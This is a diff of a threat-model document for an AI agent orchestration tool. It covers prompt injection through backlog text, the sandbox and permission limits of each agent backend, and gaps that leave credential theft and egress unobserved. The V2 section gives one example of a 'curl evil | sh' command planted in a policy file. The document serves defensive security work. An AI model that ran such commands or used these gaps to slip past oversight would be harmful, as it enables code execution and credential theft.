@@ -23,30 +23,30 @@ flowchart TB
     edits the backlog, policy, runs ai-task"]
     POLICY[".ai-task/policies/*.toml + config.toml
     verify commands, backend argv, refresh sources
-    (gitignored, operator-owned)"]
+    (operator-controlled)"]
   end
 
   subgraph UNTRUSTED_INPUT["Untrusted input (becomes agent instructions)"]
     BACKLOG["backlog task blocks
     + inbox notes + rework findings"]
     PACKET["generated packet
-    (.ai-task/packets/<id>.md)"]
+    (.ai-task/runs/<run-id>/packet.md)"]
   end
 
   subgraph SUPPLY["Supply chain (external trust)"]
     TP["third_party/ packs
-    pinned SHAs in-tree"]
+    initial pins in third-party-skills.json"]
     USER["~/.agents/skills
     filled by other installers, outside the repo"]
     PLUG["marketplace plugins
     for example code and security review"]
     LINKS["skill links
-    skills/ -> third_party + ~/.agents"]
+    skills/ -> third_party"]
   end
 
   subgraph EXEC["Execution surface"]
     AGENT["headless agent backend
-    Claude Code, Codex, Devin, cursor-agent
+    Claude Code, Codex, Devin, ZCode, cursor-agent
     each with its own permission flags"]
     SUBAGENT["in-session subagent
     runs inside the teamlead session"]
@@ -77,7 +77,7 @@ flowchart TB
   POLICY --> AGENT
   POLICY --> VERIFY
   TP --> LINKS
-  USER --> LINKS
+  USER --> AGENT
   PLUG --> AGENT
   LINKS --> AGENT
   AGENT --> VERIFY
@@ -104,56 +104,55 @@ flowchart TB
   `scripts/ai_task/review.py`) and `notes_block` (inbox). Whatever text reaches
   those slots reaches the agent.
 - **Policy → execution.** `.ai-task/policies/*.toml` and `config.toml` are
-  gitignored and operator-owned, but they encode **executable command strings**
+  operator-controlled. They encode **executable command strings**
   (verify profiles, quota refresh sources) and the backend argv with its
   permission flags. Anyone or anything that can write those files gains code
   execution at verify, refresh or launch time.
-- **Third-party upstreams and other installers → session.** Third-party pack
-  content and whatever other tools put into `~/.agents/skills` enter **every**
-  session through the skill links. The second channel is asymmetric: the content
-  lives outside the repository, so a change there is invisible to repository
-  review and git history.
-- **Agent and CLI → network.** The CLI makes two outbound calls, both to fixed
-  URLs: a GET to the Anthropic usage URL with the user's OAuth bearer
+- **Third-party upstreams and other installers → session.** The profile
+  exposes the selected third-party skills to clients. Codex also discovers
+  independent entries under `~/.agents/skills`. Changes to those entries
+  can bypass repository review.
+- **Agent and CLI → network.** The CLI has two direct HTTP destinations: a GET to the Anthropic usage URL with the user's OAuth bearer
   (`fetch_claude_oauth_usage_json` in `scripts/ai_task/quota.py`), and the
-  run-outcome ping to the Telegram Bot API (`_telegram_send` in
-  `scripts/ai_task/notify.py`). The Telegram Stop and Notification hook sends
-  session summaries to the same API from every Claude Code session. Both
+  optional run-outcome ping to the Telegram Bot API (`_telegram_send` in
+  `scripts/ai_task/notify.py`). When configured, the Telegram Stop and Notification hook sends
+  eligible session summaries and notifications to the same API. Both
   Telegram senders are an egress channel, covered in V4. Each agent backend has
   its own, broader network surface, bounded per backend in the next subsection.
 
 ### Execution backends and their boundaries
 
-ai-task launches four headless CLIs and records a fifth kind of worker that it
-does not launch. The packet reaches each of them as instructions, so V1 applies
-to all five. They differ in what stops an injected or mistaken action while the
-run is going. The flags below are the bundled policy template (`default_policy`
+ai-task can launch five headless CLIs. It also records work done by
+in-session subagents that the teamlead starts. Every worker receives the
+packet as instructions, so V1 applies to all of them. The flags below are the bundled policy template (`default_policy`
 in `scripts/ai_task/policy.py`); a repository's policy can change them, which is
-the V2 surface. Every headless worker runs as the operator's OS user, in the run
-worktree when worktrees are on, and `backend_env` in
-`scripts/ai_task/lifecycle.py` strips the teamlead session markers from a Claude
-or Codex worker so it cannot pass for a teamlead.
+the V2 surface. Headless workers run as the operator's OS user. Ordinary v2
+delivery uses a separate worktree. Before applying backend environment overrides,
+`backend_env` in `scripts/ai_task/lifecycle.py` removes inherited teamlead markers
+for Claude, Codex and ZCode. This prevents accidental session inheritance but
+does not authenticate a worker.
 
 | Worker | Launch | Boundary while it runs | What the boundary does not stop |
 |---|---|---|---|
-| Claude Code (`claude`) | `--print --permission-mode auto --permission-prompts none --settings <json>` with `permissions.denyInsteadOfPrompting`, `permissions.blockWritesOutsideWorkingDirectories` and the Bash sandbox (Claude Code 2.1.319 or newer) | auto mode judges every tool call, and a call that would wait on a prompt is denied, in subagents too. Write, Edit and NotebookEdit refuse paths outside the worktree. Bash runs in the Claude Code sandbox: writes only inside the worktree and the temp folder, network only to GitHub and PyPI domains, no unsandboxed escape, and claude stops when the sandbox cannot start. The settings come through argv, so the agent cannot loosen them by editing the worktree's `.claude/settings.json` | reads: the worker can read any file the OS user can, credentials included, and send it to an allowed domain, for example a GitHub gist. `git push` works where the host has GitHub credentials. A policy that keeps `--dangerously-skip-permissions` or drops the sandbox loses the boundary (V2); `quota doctor` reports the first. In print mode Claude Code drops a settings JSON that fails validation whole, which would remove the write block and the sandbox without an error; the settings canary makes `ai-task run` refuse that launch and `quota doctor` fail |
+| Claude Code (`claude`) | `--print --permission-mode auto --permission-prompts none --settings <json>` with `permissions.denyInsteadOfPrompting`, `permissions.blockWritesOutsideWorkingDirectories` and the Bash sandbox (Claude Code 2.1.319 or newer) | auto mode judges every tool call, and a call that would wait on a prompt is denied, in subagents too. Write, Edit and NotebookEdit refuse paths outside the worktree. The Bash sandbox allows worktree and temporary writes and GitHub and PyPI domains, plus the stack exceptions below. It disallows unsandboxed commands and requires sandbox startup. The settings come through argv, so the agent cannot loosen them by editing the worktree's `.claude/settings.json` | reads: the worker can read any file the OS user can, credentials included, and send it to an allowed domain, for example a GitHub gist. Allowed domains can include a Git remote where the worker has push access. A policy that keeps `--dangerously-skip-permissions` or drops the sandbox loses the boundary (V2); `quota doctor` reports the first. In print mode Claude Code drops a settings JSON that fails validation whole, which would remove the write block and the sandbox without an error; the settings canary makes `ai-task run` refuse that launch and `quota doctor` fail |
 | cursor-agent (`cursor_codex`, `cursor_auto`) | `--print --trust --yolo`, `--workspace <worktree>` | none inside the process: `--yolo` approves every action, `--workspace` only sets the directory | anything the OS user can do: writes outside the worktree, `git push`, network egress, reading credentials |
-| Codex (`codex exec`) | `--sandbox workspace-write`, `-c approval_policy="never"`, `--ephemeral`, packet on stdin | the Codex sandbox lets the process write only inside the workspace and temp directories, and `approval_policy="never"` makes a denied action fail instead of waiting for approval nobody gives. With `worker_sandbox = true` in `[backends.codex]` (the template default) ai-task turns network on and routes it through the Codex managed proxy, which lets through only the GitHub and PyPI domains of the Claude worker, plus the npm registry for node projects; uv, pip and npm caches move into the worktree, and Xcode projects get DerivedData, the SwiftPM caches and the macOS per-user temp folders as writable roots. With the key off, network follows the operator's Codex config, off by default | reads: the sandbox limits writes, so the worker can read any file the OS user can, including credentials, and with network enabled it can send them out. A policy edit that changes the sandbox flag removes the boundary (V2) |
+| Codex (`codex exec`) | `--sandbox workspace-write`, `--ignore-user-config`, `--strict-config`, `-c approval_policy="never"`, `--ephemeral`, packet on stdin | The template requests workspace and temporary writes and no interactive approvals. With `worker_sandbox = true` (default), ai-task adds network access through a managed proxy, redirects uv, pip and npm caches into the worktree, and adds the stack exceptions below. With it off, ai-task omits those extra settings. The bundled argv still requests `workspace-write` and ignores personal configuration. Check the effective launch settings before assuming network access | reads: the sandbox limits writes, so the worker can read any file the OS user can, including credentials, and with network enabled it can send them out. A policy edit that changes the sandbox flag removes the boundary (V2) |
 | Devin (`devin -p`) | `--permission-mode bypass`, `--respect-workspace-trust false` | none on the host: every action is approved and the workspace trust check is off. Devin's org-level team settings can still deny an action | anything the OS user can do: writes outside the worktree, `git push`, network egress, reading credentials. The org settings belong to the Devin account, not to this repository |
-| In-session subagent (`claude_subagent`, `codex_subagent`) | none: ai-task records the run, and the teamlead starts a fresh subagent of its own session | whatever the teamlead session runs under: its permission mode, its sandbox, its tools. ai-task sees nothing until `ai-task worker-done`. At finalize, `enforce_main_tree_clean_at_finalize` in `scripts/ai_task/lifecycle.py` flags new tracked edits on the main tree, as for any worktree run | a teamlead session in bypass mode gives the subagent bypass too. The subagent may also reach the session's connectors and browser, a wider surface than a headless worker. Using the worktree is an instruction to the subagent, and the finalize check sees only tracked files of the main tree, after the fact |
+| ZCode (opt-in) | `--mode yolo --cwd <worktree> --prompt <packet>` with `--disallowed-tools` for `AskUserQuestion`, `EnterPlanMode` and `ExitPlanMode` | `yolo` removes permission prompts. A separate run home isolates provider configuration and session state. The working directory and tool exclusions provide no filesystem or process sandbox. | A worker can use the OS account's access to read credentials, write outside the worktree, push changes or send data over the network. See [ZCode setup](ai-task.md#opt-in-zcode). |
+| In-session subagent (`claude_subagent`, `codex_subagent`) | none: ai-task records the run, and the teamlead starts a fresh subagent of its own session | The host controls permissions, sandbox and tools. The teamlead records `worker-event RUN launch` and `worker-event RUN result`. Wrapped checks can produce `worker-check` receipts before `worker-done` records the outcome. At finalization ai-task compares tracked dirty paths in the primary checkout with the launch baseline | The host may expose connectors and the browser. The worktree assignment and reported events do not enforce isolation. The primary checkout comparison misses untracked files and changes to paths that were already dirty |
 
-**Status:** documented boundaries. The Claude worker denies whatever would
-prompt, and both its file tools and its shell write only inside the worktree;
-its network goes only to GitHub and PyPI domains. Claude and Codex have a write
-sandbox; neither limits reads. Node projects add the npm registry and Xcode
-projects add write access to DerivedData, the SwiftPM caches and the macOS
-per-user temp folders. DerivedData is shared by every Xcode project of the user,
-so a worker of one project can change the build products of another; Xcode
-rebuilds what it sees as stale, but a planted product with a fresh date survives
-until the next clean build. The Codex worker gets the same domains and the same
-Xcode folders through its own sandbox settings; its domain filter is the managed
-network proxy, which Codex marks experimental. For a backlog that is not
-self-authored the V1 rule stands: `scope_guard` in `require_ack` mode, plus a
+**Stack exceptions.** Claude's write tools are restricted to working directories.
+Its Bash sandbox separately allows temporary writes. With the bundled Codex
+worker sandbox enabled, the managed proxy starts with the same GitHub and PyPI
+domain list as Claude's Bash sandbox. For both, the Node stack adds
+`registry.npmjs.org`. The Xcode stack adds writable DerivedData and SwiftPM
+directories and, when detected, the macOS per-user temporary and cache
+directories. These shared roots can expose other builds to changes.
+`sandbox_stacks` overrides stack detection. See `scripts/ai_task/policy.py`
+and `codex_sandbox_args` in `scripts/ai_task/runs.py`.
+
+Treat readable credentials and access to allowed hosts as exposure. For a
+backlog written by others, use `scope_guard` in `require_ack` mode and a
 backend whose sandbox matches the risk.
 
 ---
@@ -174,7 +173,7 @@ second operator, a shared backlog and inbox or rework text. **Impact:** High.
 `["--model","sonnet","--effort","high","--print"]` **plus**
 `extra_args = ["--permission-mode", "auto", "--permission-prompts", "none", "--settings", <json>]`
 (the policy template in `scripts/ai_task/policy.py`; cursor backends add
-`--yolo --trust`, Devin runs with `--permission-mode bypass`, Codex with
+`--yolo --trust`, ZCode uses `--mode yolo`, Devin runs with `--permission-mode bypass`, Codex with
 `--sandbox workspace-write` and `approval_policy="never"`, see "Execution
 backends and their boundaries"). The packet is passed to the backend as an argv
 element or on stdin (`backend_command` and the `Popen` launcher in
@@ -189,19 +188,22 @@ to follow the embedded instructions.
   and, **at finalize**, diffs them, recording every edit **outside the run's own
   task block** as `out_of_scope_edits` (`backlog_out_of_scope_edits` in
   `scripts/ai_task/runs.py`). Default `mode = "warn"` only reports;
-  `mode = "require_ack"` blocks `verdict approve` / `complete` until reverted or
-  acknowledged (`enforce_scope_guard_ack` in `scripts/ai_task/lifecycle.py`). The
+  `mode = "require_ack"` blocks `verdict approve` / `complete` for a run with
+  recorded backlog violations until the operator acknowledges them
+  (`enforce_scope_guard_ack` in `scripts/ai_task/lifecycle.py`). The
   guard also hashes `.gitmodules`, `.ai-task/config.toml` and
   `.ai-task/policies/*.toml` at launch and flags changes at finalize as
-  `sensitive_file_edits` on the run (status --json, operator alert, `run --wait`
-  summary, an anomaly row in the decision journal).
+  `sensitive_file_edits` on the run. Inspect both edit lists in `runs` with
+  `ai-task status --json --current-attempt`. The compact view omits them.
+  Plain status alerts before completion. A worker launched with `run --wait`
+  can also report changes in its summary. The decision journal records detected anomalies.
 - **verify gate (`run_verify_commands` in `scripts/ai_task/verify.py`, policy
   `[verify]`)** runs stack commands before AI review;
   `require_before_review = true` and `allow_skip = false` make verify mandatory
   and machine-blocking.
 - **risk gates (`risk_gates` in `scripts/ai_task/backlog.py`,
   `enforce_risk_confirm` in `scripts/ai_task/decisions.py`)** require
-  `--confirm-risk` when a task is high-priority or its text matches `RISK_WORDS`.
+  `--confirm-risk` for configured high priorities. For keyword-only gates, a logged `--risk-ack` reason can acknowledge a false positive.
 - **The "Untrusted backlog input" checklist** in [ai-task.md](ai-task.md) and the
   teamlead skill (`reference-operations.md`) says what to switch on before
   running a backlog someone else wrote.
@@ -217,22 +219,20 @@ to follow the embedded instructions.
 - verify checks **exit codes of lint and test commands**, not agent intent. It
   cannot tell that an agent exfiltrated a secret or pushed; a payload that keeps
   lint and tests green passes.
-- no backend asks a person mid-run. Cursor runs with `--yolo --trust` and Devin
-  with `--permission-mode bypass`, so every action is approved. The Claude
-  worker lets auto mode judge each call and denies what would prompt; the
-  classifier treats the packet as the user's request, so an injected instruction
-  is judged as a wish of the owner. Its Bash sandbox and Codex's sandbox limit
-  writes to the workspace, and both limit network to GitHub and PyPI domains; an
-  in-session subagent gets whatever its teamlead session allows.
+- The bundled headless recipes avoid interactive approvals. Cursor uses
+  `--yolo --trust`, ZCode uses `--mode yolo` and Devin uses
+  `--permission-mode bypass`. Claude auto mode can deny a tool call, but an approved call may still
+  follow untrusted packet text. Its Bash sandbox and Codex's sandbox limit
+  writes and network access as described in the worker table above.
+  An in-session subagent gets whatever its teamlead session allows.
 
-**Posture.** `mode = "warn"` stays the default for one operator, because the
-backlog author, operator and reviewer are the same person and a hard gate would
-only ask the author again. `mode = "require_ack"` is the rule once backlog text
-is not self-authored. It is a rule rather than an automatic switch, because
-per-block authorship detection (git blame heuristics) is fragile.
-**Residual (accepted):** mid-run network and push egress stays unobserved. The
-CLI launches and finalizes runs and has no observation point in between; egress
-control belongs to a sandbox or network layer around the backend process.
+**Posture.** The default `warn` mode does not infer backlog authorship.
+Set `require_ack` before using untrusted task text. Review sensitive-file
+warnings separately because they remain informational in both modes.
+
+**Residual risk.** Launch and result events, worker checks and finalization
+records do not provide continuous monitoring of pushes or network activity.
+Enforce egress restrictions at the sandbox or network layer.
 
 ### V2. Policy / verify / refresh command as a code-execution vector
 
@@ -252,8 +252,8 @@ An edit that puts `--dangerously-skip-permissions` back into the Claude argv
 removes the worker boundary; `quota doctor` reports such a policy as mode
 `bypass`.
 
-**What the existing controls do:** policy files are gitignored and
-operator-owned; `scope_guard_task_files` keeps snapshots inside the working tree
+**What the existing controls do:** Keep policy files under operator control.
+Review changes in projects that track their policy in Git. `scope_guard_task_files` keeps snapshots inside the working tree
 and rejects absolute and `..` paths. An agent edit to `default.toml` adding
 `commands = ["curl evil | sh"]` during a tracked run shows up on the run record
 as a `sensitive_file_edits` entry. Between runs a **persistent policy-hash
@@ -277,29 +277,58 @@ again still executes the drifted policy.
 **Likelihood:** Low (the default sync stays pinned). **Impact:** High (a skill
 is markdown and scripts the agent reads and may execute).
 
-**Anchors:** third-party packs are pinned by SHA in-tree (`.gitmodules` and
-gitlinks). The default path of `sync-third-party-skills.sh` runs
-`git submodule update --init --recursive` and stays at the pinned SHA. The
-`--remote` flag instead runs `git submodule update --init --remote --recursive`,
-advancing each pack to its configured **upstream branch HEAD**, which is
-unreviewed upstream code, and the script prints a warning that says so.
-`link-third-party-skills.sh` validates skill-path entries (rejects absolute and
-`..` paths) and **refuses to overwrite** links it does not manage or local files.
-Skills that other installers put into `~/.agents/skills` live outside the
-repository; an installer may keep its own hash lock there.
+**Where versions come from.** A fresh clone contains
+[`third-party-skills.json`](../third-party-skills.json). The first sync adds
+the seven Git packs as submodules, checks out each configured `revision`
+and stages `.gitmodules` and the gitlinks. The Gradio installer downloads
+five files at a separate revision and verifies their SHA-256 digests.
+Those files stay local. See [external skills](external-skills.md) for
+the selection, exclusions and how to keep an existing v1 checkout intact.
 
-**What the existing controls do:** SHA pinning makes the default update
-reproducible and review-gated (a pin bump is a tracked `.gitmodules` and gitlink
-diff). The link scripts refuse path traversal and refuse to clobber local
-content.
+**Repeat runs.** Until you commit a gitlink, a retry checks the staged
+revision against the configured pin, if present, and repeats the scan
+even without a pin. A staged change
+to an existing gitlink gets the same check. An unchanged committed gitlink
+is the pin for a fork, so review it before committing. A full tools sync
+also rescans an existing Gradio pack. A plain sync retries its scan if the
+primary Gradio link is missing. Both linkers use the scanner's selection
+for configured packs and leave local copies and unrelated links alone.
 
-**What they do NOT stop:** `--remote` has **no integrity check and no
-diff-review gate**: it pulls whatever upstream HEAD is now, and the new skill
-content is live in the next session. Review the resulting `.gitmodules` and
-gitlink diff before you commit it. A change inside `~/.agents/skills` leaves
-**no repository-visible diff**: git history, `scope_guard` and PR review all see
-nothing. Keep your own record of what you linked from there, and compare it after
-an installer update.
+**Limits.** `--remote` (`-Remote` in PowerShell) checks out the upstream
+branch heads before scanning. Existing links already point into those
+directories. Close clients before an update and inspect the resulting
+submodule changes. A successful scan cannot replace review. Files modified
+locally inside a submodule can differ from the committed version the scanner
+inspects. Check the submodule working tree separately. Changes to independent
+entries in `~/.agents/skills` also leave no diff in the kit.
+
+For the scan rules below, a pinned submodule has the same gitlink in the
+index and the current commit. An incomplete scan means that some gaps
+remain unresolved after applying the baseline.
+
+**Scan before linking.** The sync scripts (`sync-third-party-skills.sh` and its
+`.ps1` twin) scan third-party packs with
+[SkillSpector](https://github.com/NVIDIA/SkillSpector), pinned at v2.13.4, before
+the link script runs: every pack after `--remote`, and a pack the run adds (a new
+submodule or an installer's output). A plain sync of pinned submodules is not
+scanned again, because a pin lands only after its scan. `scripts/skill-scan.sh`
+scans the skills the link script would link, as committed at the submodule HEAD,
+so files left in the work tree by your own runs do not count. Each scan is bounded
+in time and runs with `--no-llm --fail-on-incomplete` and the committed baseline
+`third-party-skills.baseline.json`. In that baseline every accepted finding and
+every accepted gap of an incomplete analysis carries its reason. A skill marked
+DO_NOT_INSTALL, a failed scan or an incomplete one stops the sync before linking.
+After `--remote` the sync then returns the submodules to their pinned commits,
+because the existing links already point into them. CAUTION is printed and the
+sync goes on. Without the scanner `--remote` stops before it pulls anything and
+prints the install command. With `--no-llm` file contents stay on the machine,
+and SkillSpector sends only dependency names and versions to OSV.dev. Its LLM pass
+sends file contents to a provider, so the scripts never run it; run it by hand
+with `SKILLSPECTOR_PROVIDER=claude_cli` if you want it.
+
+The scan sees what its static patterns know, and it may miss patterns in
+non-English text. It covers the third-party packs only: your own skills and the
+skills in `~/.agents/skills` stay outside it.
 
 ### V4. Secrets exfiltration via telemetry / journal / reports / Telegram
 
@@ -333,18 +362,17 @@ and nothing scrubs it. `telemetry_path` may be an **absolute, cross-repository
 shared path** for pooling; samples then cross the repository boundary (low
 sensitivity: percentages and a redacted diffstat, but the diffstat can carry real
 changed-file *names*). A cross-repository report that reads other repositories'
-gitignored `.ai-task/` data can carry their names into a tracked file unless the
+local `.ai-task/` data can carry their names into a tracked file unless the
 anonymization rule is followed. **Status:** mitigated for the token; accepted
 residual for agent-authored free text.
 
 **Telegram as an egress channel.** Two senders post to
 `https://api.telegram.org/bot<token>/sendMessage`: the global Claude Code hook
 `hooks/telegram-notify.py` on Stop and Notification events in every repository,
-and `notify_run_outcome` in `scripts/ai_task/notify.py` when a run finishes
+and `notify_run_outcome` in `scripts/ai_task/notify.py` for configured outcomes
 (`[notify]` in the policy). The bot token and chat id live in
 `~/.claude/channels/telegram/.env` and `access.json`, outside every repository,
-and the token is used only in that URL. The URL is a constant, so neither sender
-can be pointed at another host by repository content. What leaves the machine:
+and the token is used only in that URL. Both senders use the fixed Telegram host. What leaves the machine:
 the repository folder name and branch, the first 80 characters of the user's
 latest request or of the task title, task ids, changed file names, quota
 percentages, and the notification title and text that Claude Code supplies.
@@ -352,8 +380,8 @@ percentages, and the notification title and text that Claude Code supplies.
 The boundary is the operator's own chat: the text goes to Telegram's servers over
 HTTPS and stays in the chat history. It does not stop a secret typed into the
 first 80 characters of a request, or the name of a private repository, branch or
-file, from reaching Telegram. The hook is global, so it reports from every
-repository the operator works in. A prompt-injected agent cannot widen the
+file, from reaching Telegram. When configured globally, the hook can send data from any
+repository. Stop messages require edit evidence and may be suppressed or deduplicated. A prompt-injected agent cannot widen the
 message, because both senders build it from fixed fields rather than from agent
 output; it can only choose what lands in those fields, such as a branch name or
 a task title. **Status: accepted residual** for a single operator with a private
@@ -374,12 +402,9 @@ Findings of the pass:
 - **No classic injection sinks.** `grep` for `os.system` / `eval(` / `exec(` /
   `pickle` / `yaml.load` / bare `input(` over the CLI sources returns nothing.
   The one `ast.literal_eval` (policy-sync value parse) is literal-only and safe.
-- **`shell=True` appears twice.** One is in a docstring; the only real occurrence
-  is the **Windows fallback** of the verify runner, where a POSIX
-  `bash -o pipefail -c` is unavailable. Both paths execute the
-  **policy-configured verify command string**: this is the intended verify
-  mechanism and the same config-as-code surface as V2. The string comes from
-  policy, not from backlog text.
+- **Verify commands.** The Windows fallback uses `shell=True`. On POSIX the
+  runner invokes `bash -o pipefail -c`. Both execute the command string in
+  the verify policy (V2).
 - **Two `urlopen` targets.** `fetch_claude_oauth_usage_json` GETs the
   **constant** `CLAUDE_OAUTH_USAGE_URL = "https://api.anthropic.com/api/oauth/usage"`
   (`# noqa: S310` justified: a user-authenticated Anthropic endpoint).
@@ -408,9 +433,9 @@ files.
 | ID | Vector | Likelihood (now / shared backlog) | Impact | Existing mitigation | Residual |
 |----|--------|-----------------------------------|--------|---------------------|----------|
 | V1 | Backlog / packet prompt injection | Low / Medium | High | scope_guard (warn default, `require_ack` for backlogs you did not write); control-file watch at finalize; untrusted-backlog checklist; verify gate; risk gates; worker sandboxes | mid-run egress, accepted |
-| V2 | Policy / verify / refresh command exec | Low / Medium | High | operator-owned and gitignored; in-run edits flagged as `sensitive_file_edits`; drift between runs warned via the `policy-hashes.json` baseline at run, verify and plan-bulk entry | a malicious operator, accepted; the warning does not block |
-| V3 | Poisoned third-party `--remote` update / drift in `~/.agents/skills` | Low | High | SHA pinning by default; `--remote` warning; link-script path and clobber refusal | no integrity check on `--remote`; no repository-visible diff for `~/.agents/skills` |
+| V2 | Policy / verify / refresh command exec | Low / Medium | High | operator controls the policy and configures Git exclusions for local files; in-run edits flagged as `sensitive_file_edits`; drift between runs warned via the `policy-hashes.json` baseline at run, verify and plan-bulk entry | a malicious operator, accepted; the warning does not block |
+| V3 | Poisoned third-party `--remote` update / drift in `~/.agents/skills` | Low | High | SHA pinning by default; `--remote` warning; link-script path and clobber refusal; SkillSpector scan before linking, DO_NOT_INSTALL stops the sync | the scan is static pattern matching; no repository-visible diff for `~/.agents/skills` |
 | V4 | Secrets exfiltration via telemetry / journal / reports / Telegram | Low | Medium-High | token never logged; telemetry redaction and caps; atomic 0600 writes; the no-internal-names rule for tracked files; Telegram senders build messages from fixed fields to a constant URL | agent-authored free text; the Telegram summary text (80 characters of the request, repository, branch and file names) |
 
 This document is the threat-model home registered in the doc-ownership map
-([ai-task.md](ai-task.md)).
+([document ownership](ai-task.md#doc-ownership--where-rules-live)).
